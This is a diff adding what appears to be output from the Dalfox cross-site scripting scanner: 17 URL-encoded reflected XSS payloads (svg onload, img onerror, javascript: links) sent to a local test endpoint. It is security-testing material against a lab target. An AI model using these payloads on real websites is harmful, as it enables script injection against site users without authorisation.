@@ -1,0 +1,21 @@
+: 
+original: 17
+: 17
+==================================================
+ #1: http://localhost:8888/xss/reflect?in=&q=test%27%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60+class%3Ddalfox%3E
+ #2: http://localhost:8888/xss/reflect?input=&q=test%22%3E%3Csvg%2Fclass%3D%22dalfox%22onLoad%3Dalert%281%29%3E
+ #3: http://localhost:8888/xss/reflect?param=&q=test%22%3E%3Csvg%2Fclass%3D%22dalfox%22onLoad%3Dalert%281%29%3E
+ #4: http://localhost:8888/xss/reflect?q=test%22%3Easd&test=
+ #5: http://localhost:8888/xss/reflect?q=test%22%3E%3Cd3%22%3C%22%2Fonclick%3D%22%3E%5Bconfirm%60%60%5D%22%3C%22%3Ez&test=
+ #6: http://localhost:8888/xss/reflect?q=test%27%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60%3E&test=
+ #7: http://localhost:8888/xss/reflect?q=test%22%3E%3CSvG%2Fonload%3Dalert%281%29+id%3Ddalfox%3E&test=
+ #8: http://localhost:8888/xss/reflect?q=test%27%3E%3CsVg%2Fonload%3Dalert%281%29+id%3Ddalfox%3E&search=
+ #9: http://localhost:8888/xss/reflect?in=&q=test%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60+class%3Ddalfox%3E
+ #10: http://localhost:8888/xss/reflect?input=&q=test%22%3E%3CSvG%2Fonload%3Dalert%281%29+id%3Ddalfox%3E
+ #11: http://localhost:8888/xss/reflect?param=&q=test%22%3E%3Ca+href%3D%22javascript%26colon%3Balert%281%29%22%3Eclick
+ #12: http://localhost:8888/xss/reflect?param=&q=test%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60%3E
+ #13: http://localhost:8888/xss/reflect?param=&q=test%22%3E%3Csvg%2Fclass%3D%22dalfox%22onLoad%3Dalert%281%29%3E
+ #14: http://localhost:8888/xss/reflect?q=test%22%3E%3Csvg%2Fclass%3D%22dalfox%22onLoad%3Dalert%281%29%3E&test=
+ #15: http://localhost:8888/xss/reflect?q=test%22%3E%3Ca+href%3Djavas%26%2399%3Bript%3Aalert%281%29%2Fclass%3Ddalfox%3Eclick&test=
+ #16: http://localhost:8888/xss/reflect?q=test%22%3E%3Cscript%2F%22%3Ca%22%2Fsrc%3Ddata%3A%3D%22.%3Ca%2C%5B%5D.some%28confirm%29%3E&search=
+ #17: http://localhost:8888/xss/reflect?q=test%22%3E%3Csvg%2Fclass%3D%22dalfox%22onLoad%3Dalert%281%29%3E&search=
